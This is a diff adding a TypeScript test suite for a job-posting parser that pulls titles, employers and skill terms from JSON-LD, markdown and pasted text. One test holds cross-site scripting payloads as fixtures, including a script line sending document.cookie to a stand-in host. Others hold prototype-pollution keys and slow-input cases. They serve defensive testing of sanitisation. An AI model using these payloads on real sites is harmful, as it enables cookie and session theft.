@@ -1,0 +1,314 @@
+import assert from "node:assert/strict";
+import { test } from "node:test";
+import { parsePastedPosting, parsePosting } from "../../shared/posting.ts";
+import type { ParsedPosting } from "../../shared/posting.ts";
+
+function page(jsonLd: string, body = ""): string {
+  return `<!doctype html><html><head><title>Jobs</title>
+<script>window.dataLayer = [];</script>
+<script type="application/ld+json">${jsonLd}</script>
+</head><body>${body}</body></html>`;
+}
+
+const nursePosting = {
+  "@context": "https://schema.org",
+  "@type": "JobPosting",
+  title: "Registered Nurse - Oncology",
+  hiringOrganization: { "@type": "Organization", name: "Harbour Street Infirmary" },
+  description:
+    "<p>Harbour Street Infirmary is a friendly teaching hospital.</p><h3>Requirements</h3><ul>" +
+    "<li>NMC Registration</li><li>Experience in <strong>oncology</strong> and palliative care</li>" +
+    "<li>IV therapy and wound care</li><li>Good communication skills</li><li>Epic or Cerner</li></ul>" +
+    "<h3>Benefits</h3><ul><li>Pension and a Blue Light Card</li></ul>",
+};
+
+function checkShape(posting: ParsedPosting): void {
+  assert.ok(posting.terms.length <= 24);
+  assert.equal(new Set(posting.terms).size, posting.terms.length);
+  for (const text of [posting.title ?? "", posting.employer ?? "", ...posting.terms]) {
+    assert.ok(!/[<>\u0000-\u001f]/.test(text), `markup or control characters left in: ${text}`);
+  }
+  assert.ok((posting.title ?? "").length <= 120);
+  assert.ok((posting.employer ?? "").length <= 80);
+  for (const term of posting.terms) assert.ok(term.split(" ").length <= 4 && term.length <= 48, term);
+}
+
+test("parsePosting reads a JobPosting from JSON-LD", () => {
+  const posting = parsePosting({ html: page(JSON.stringify(nursePosting)), markdown: "# Something else", url: null });
+  checkShape(posting);
+  assert.equal(posting.source, "jsonld");
+  assert.equal(posting.title, "Registered Nurse - Oncology");
+  assert.equal(posting.employer, "Harbour Street Infirmary");
+  for (const term of ["NMC Registration", "oncology", "palliative care", "IV therapy", "wound care", "Epic", "Cerner"]) {
+    assert.ok(posting.terms.includes(term), `missing ${term} in ${posting.terms.join(" | ")}`);
+  }
+});
+
+test("parsePosting puts specific terms first and leaves out the employer and the title", () => {
+  const posting = parsePosting({ html: page(JSON.stringify(nursePosting)) });
+  assert.equal(posting.terms[0], "NMC Registration", "a certificate is the most specific");
+  assert.equal(posting.terms.at(-1), "communication skills", "a general skill is the least specific");
+  assert.ok(!posting.terms.some((term) => /harbour|infirmary|registered nurse/i.test(term)));
+});
+
+test("parsePosting finds the JobPosting in arrays, @graph and typed lists", () => {
+  const organisation = { "@type": "Organization", name: "Not the job" };
+  const shapes = [
+    [organisation, nursePosting],
+    { "@context": "https://schema.org", "@graph": [organisation, { "@type": "WebPage" }, nursePosting] },
+    { ...nursePosting, "@type": ["JobPosting", "Thing"] },
+    { "@type": "WebPage", mainEntity: nursePosting },
+    { "@type": "ItemList", itemListElement: [{ "@type": "ListItem", item: nursePosting }] },
+    { ...nursePosting, "@type": "https://schema.org/JobPosting" },
+  ];
+  for (const shape of shapes) {
+    const posting = parsePosting({ html: page(JSON.stringify(shape)) });
+    assert.equal(posting.source, "jsonld");
+    assert.equal(posting.title, "Registered Nurse - Oncology");
+    assert.ok(posting.terms.includes("wound care"));
+  }
+});
+
+test("parsePosting reads a description that is escaped HTML", () => {
+  const escaped = nursePosting.description.replaceAll("<", "&lt;").replaceAll(">", "&gt;");
+  const twice = escaped.replaceAll("&", "&amp;");
+  for (const description of [escaped, twice]) {
+    const posting = parsePosting({ html: page(JSON.stringify({ ...nursePosting, description })) });
+    checkShape(posting);
+    assert.ok(posting.terms.includes("palliative care"), posting.terms.join(" | "));
+    assert.equal(posting.terms[0], "NMC Registration");
+  }
+});
+
+test("parsePosting repairs common JSON damage", () => {
+  const good = JSON.stringify(nursePosting);
+  const damaged = [
+    good.replace(/}$/, ",}"),
+    good.replace('"title"', '\n\t"title"').replace("friendly teaching", "friendly\nteaching"),
+    `<!--${good}-->`,
+    `//<![CDATA[\n${good}\n//]]>`,
+  ];
+  for (const jsonLd of damaged) {
+    const posting = parsePosting({ html: page(jsonLd) });
+    assert.equal(posting.source, "jsonld", jsonLd.slice(0, 40));
+    assert.equal(posting.employer, "Harbour Street Infirmary");
+    assert.ok(posting.terms.includes("Cerner"));
+  }
+});
+
+test("parsePosting falls back to markdown when the JSON-LD cannot be used", () => {
+  const markdown = [
+    "[Skip to content](https://example.com/#main)",
+    "# Warehouse Operative at Castleford Distribution",
+    "![logo](https://example.com/logo.png)",
+    "## About us",
+    "We move parcels and care about Python.",
+    "## What you'll need",
+    "- A **forklift licence** (counterbalance)",
+    "- Order picking with [RF scanners](https://example.com/rf)",
+    "- Manual handling",
+    "## Benefits",
+    "- Free parking",
+  ].join("\n");
+  const unusable = [
+    '{"@type":"JobPosting","title":"Broken',
+    JSON.stringify({ "@type": "Organization", name: "No job here" }),
+    "",
+  ];
+  for (const jsonLd of unusable) {
+    const posting = parsePosting({ html: page(jsonLd), markdown, url: "https://example.com/jobs/1" });
+    checkShape(posting);
+    assert.equal(posting.source, "markdown");
+    assert.equal(posting.title, "Warehouse Operative");
+    assert.equal(posting.employer, "Castleford Distribution");
+    assert.deepEqual(posting.terms.slice(0, 4).sort(), ["Manual handling", "Order picking", "RF scanners", "forklift licence"]);
+    assert.equal(posting.terms.at(-1), "Python", "terms outside the requirements rank last");
+  }
+});
+
+test("parsePosting keeps the JSON-LD title when the terms come from markdown", () => {
+  const bare = { "@type": "JobPosting", title: "Sous Chef", hiringOrganization: "The Copper Kettle" };
+  const posting = parsePosting({ html: page(JSON.stringify(bare)), markdown: "Requirements:\n- HACCP\n- Menu planning" });
+  assert.equal(posting.title, "Sous Chef");
+  assert.equal(posting.employer, "The Copper Kettle");
+  assert.deepEqual(posting.terms, ["Menu planning", "HACCP"]);
+});
+
+test("parsePosting picks the posting that matches the address", () => {
+  const other = { ...nursePosting, title: "Porter", url: "https://example.com/jobs/7" };
+  const wanted = { ...nursePosting, title: "Midwife", url: "https://www.example.com/jobs/9/" };
+  const html = page(JSON.stringify([other, wanted]));
+  assert.equal(parsePosting({ html, url: "https://example.com/jobs/9?source=feed" }).title, "Midwife");
+  assert.equal(parsePosting({ html, url: "https://example.com/jobs/404" }).title, "Porter");
+});
+
+test("parsePosting reads schema.org fields beside the description", () => {
+  const posting = parsePosting({
+    html: page(
+      JSON.stringify({
+        "@type": "JobPosting",
+        title: "Accounts Assistant",
+        hiringOrganization: "Fenwick & Lowe LLP",
+        skills: ["Xero", { "@type": "DefinedTerm", name: "Bank reconciliation" }],
+        qualifications: "AAT Level 3 or part-qualified ACCA",
+        educationRequirements: { "@type": "EducationalOccupationalCredential", credentialCategory: "bachelor degree" },
+        experienceRequirements: { "@type": "OccupationalExperienceRequirements", monthsOfExperience: 24 },
+        description: "Join our team.",
+      }),
+    ),
+  });
+  assert.equal(posting.employer, "Fenwick & Lowe LLP");
+  for (const term of ["Xero", "Bank reconciliation", "AAT", "ACCA", "bachelor degree"]) {
+    assert.ok(posting.terms.includes(term), `missing ${term} in ${posting.terms.join(" | ")}`);
+  }
+});
+
+test("parsePosting caps the terms at 24", () => {
+  const skills = [
+    "Python", "JavaScript", "TypeScript", "Java", "Kotlin", "Scala", "SQL", "HTML", "CSS", "Angular", "Django",
+    "Laravel", "GraphQL", "Docker", "Kubernetes", "Terraform", "Ansible", "Jenkins", "Git", "Linux", "MySQL",
+    "MongoDB", "Redis", "Kafka", "Selenium", "Agile", "Scrum", "Jira", "Android", "Flutter", "Grafana",
+  ];
+  const posting = parsePosting({ html: page(JSON.stringify({ "@type": "JobPosting", title: "Developer", skills })) });
+  assert.equal(posting.terms.length, 24);
+  checkShape(posting);
+});
+
+test("parsePosting strips markup and scripts from hostile fields", () => {
+  const hostile = {
+    "@type": "JobPosting",
+    title: '<img src=x onerror="alert(1)">Cashier<script>alert(2)</script>',
+    hiringOrganization: { name: "Northgate &lt;b&gt;Stores&lt;/b&gt; \u202e\u0000" },
+    description:
+      '<style>li{color:red}</style><p onclick="steal()">Cash handling &amp; till operation</p>' +
+      "<script>document.location='https://evil.example/?c='+document.cookie</script>" +
+      "&lt;script&gt;alert(3)&lt;/script&gt; Loss prevention <a href=\"javascript:alert(4)\">Upselling</a>",
+  };
+  // A site that embeds JSON safely writes "<" as \u003c, so the script element is not cut short.
+  const posting = parsePosting({ html: page(JSON.stringify(hostile).replaceAll("<", "\\u003c")) });
+  checkShape(posting);
+  assert.equal(posting.source, "jsonld");
+  assert.equal(posting.title, "Cashier");
+  assert.equal(posting.employer, "Northgate Stores");
+  assert.deepEqual([...posting.terms].sort(), ["Cash handling", "Loss prevention", "Upselling", "till operation"]);
+
+  // Written raw, the first </script> ends the element, as it does in a browser. Nothing leaks.
+  const cut = parsePosting({ html: page(JSON.stringify(hostile)), markdown: "# Cashier\nCash handling" });
+  checkShape(cut);
+  assert.equal(cut.source, "markdown");
+  assert.deepEqual(cut.terms, ["Cash handling"]);
+});
+
+test("parsePosting ignores wrong types and reserved keys", () => {
+  const odd = [
+    { "@type": "JobPosting", title: { toString: "x" }, hiringOrganization: 42, description: ["Python", ["SQL"], null, 7] },
+    { "@type": "JobPosting", title: null, description: null, skills: { name: { name: { name: { name: "Docker" } } } } },
+    JSON.parse('{"@type":"JobPosting","__proto__":{"title":"Polluted"},"constructor":{"prototype":{"x":1}},"title":"Chef"}'),
+    { "@type": 7, title: "Not a posting" },
+    "JobPosting",
+    null,
+    [[[[[[[[[[nursePosting]]]]]]]]]],
+  ];
+  for (const value of odd) {
+    const posting = parsePosting({ html: page(JSON.stringify(value)) });
+    checkShape(posting);
+  }
+  assert.equal(({} as Record<string, unknown>)["title"], undefined, "nothing was added to Object.prototype");
+  const first = parsePosting({ html: page(JSON.stringify(odd[0])) });
+  assert.equal(first.title, null);
+  assert.equal(first.employer, null);
+  assert.deepEqual(first.terms.sort(), ["Python", "SQL"]);
+});
+
+test("parsePosting finishes quickly on input built to be slow", () => {
+  const slow: { html?: string; markdown?: string }[] = [
+    { html: "<".repeat(1_000_000) },
+    { html: "<script>".repeat(150_000) },
+    { html: "<script type='application/ld+json'>".repeat(40_000) },
+    { html: `<script type="application/ld+json">${"[".repeat(250_000)}</script>` },
+    { html: `<script type="application/ld+json">${'{"@graph":'.repeat(20_000)}1${"}".repeat(20_000)}</script>` },
+    { html: `<script type="application/ld+json">{"a":1${", ".repeat(100_000)}}</script>` },
+    { html: `<script type="application/ld+json">${JSON.stringify({ "@type": "JobPosting", description: "&lt;".repeat(100_000) })}</script>` },
+    { html: "&".repeat(1_000_000) },
+    { html: "<p".repeat(300_000) },
+    { markdown: "![".repeat(100_000) },
+    { markdown: "[a](".repeat(50_000) },
+    { markdown: "**".repeat(100_000) },
+    { markdown: `# ${" ".repeat(150_000)}x` },
+    { markdown: "#\n".repeat(100_000) },
+    { markdown: `${"a ".repeat(90_000)}at B` },
+    { markdown: "About ".repeat(30_000) },
+    { markdown: "Certified ".repeat(20_000) },
+    { markdown: "requirements: ".repeat(15_000) },
+  ];
+  for (const input of slow) {
+    const started = performance.now();
+    const posting = parsePosting({ ...input, url: "https://example.com/" });
+    const elapsed = performance.now() - started;
+    assert.ok(elapsed < 4000, `${(input.html ?? input.markdown ?? "").slice(0, 30)} took ${Math.round(elapsed)} ms`);
+    checkShape(posting);
+    const pasted = parsePastedPosting(input.markdown ?? input.html ?? "");
+    checkShape(pasted);
+  }
+});
+
+test("parsePosting returns an empty result for empty input", () => {
+  for (const input of [{}, { html: null, markdown: null, url: null }, { html: "", markdown: "   " }]) {
+    assert.deepEqual(parsePosting(input), { title: null, employer: null, terms: [], source: "markdown" });
+  }
+  assert.deepEqual(parsePastedPosting(""), { title: null, employer: null, terms: [], source: "pasted" });
+});
+
+test("parsePosting reads the page text when there is no markdown", () => {
+  const html =
+    "<html><body><h1>Electrician</h1><h2>Requirements</h2><ul><li>18th Edition</li><li>ECS Card</li></ul></body></html>";
+  const posting = parsePosting({ html });
+  assert.equal(posting.title, "Electrician");
+  assert.deepEqual(posting.terms, ["18th Edition", "ECS Card"]);
+});
+
+test("parsePastedPosting reads a pasted posting", () => {
+  const posting = parsePastedPosting(
+    [
+      "Primary School Teacher",
+      "Company: Oakfield Primary School",
+      "",
+      "About the role",
+      "You will teach a Year 4 class of 30.",
+      "",
+      "Essential:",
+      "• Qualified Teacher Status (QTS)",
+      "• Strong behaviour management and lesson planning",
+      "• Experience of phonics at Key Stage 2",
+      "",
+      "Desirable:",
+      "• Forest School training, Makaton",
+      "",
+      "Salary: M1 to M6",
+    ].join("\r\n"),
+  );
+  checkShape(posting);
+  assert.equal(posting.source, "pasted");
+  assert.equal(posting.title, "Primary School Teacher");
+  assert.equal(posting.employer, "Oakfield Primary School");
+  for (const term of ["Qualified Teacher Status", "behaviour management", "lesson planning", "phonics", "Key Stage 2"]) {
+    assert.ok(posting.terms.includes(term), `missing ${term} in ${posting.terms.join(" | ")}`);
+  }
+  assert.equal(posting.terms[0], "Qualified Teacher Status");
+  assert.ok(!posting.terms.some((term) => /oakfield/i.test(term)));
+});
+
+test("parsePastedPosting reads labelled lines and a title with its employer", () => {
+  const labelled = parsePastedPosting("Position: Sous Chef\nEmployer - The Copper Kettle\nMust have HACCP.");
+  assert.equal(labelled.title, "Sous Chef");
+  assert.equal(labelled.employer, "The Copper Kettle");
+  assert.deepEqual(labelled.terms, ["HACCP"]);
+
+  const placed = parsePastedPosting("Barista at Blue Heron Coffee\nLatte art and cash handling.");
+  assert.equal(placed.title, "Barista");
+  assert.equal(placed.employer, "Blue Heron Coffee");
+  assert.deepEqual(placed.terms.sort(), ["Latte art", "cash handling"]);
+
+  const sentence = parsePastedPosting("We are hiring a nurse to join our ward in Leeds from next month.\nWound care.");
+  assert.equal(sentence.title, null, "an opening sentence is not a title");
+});
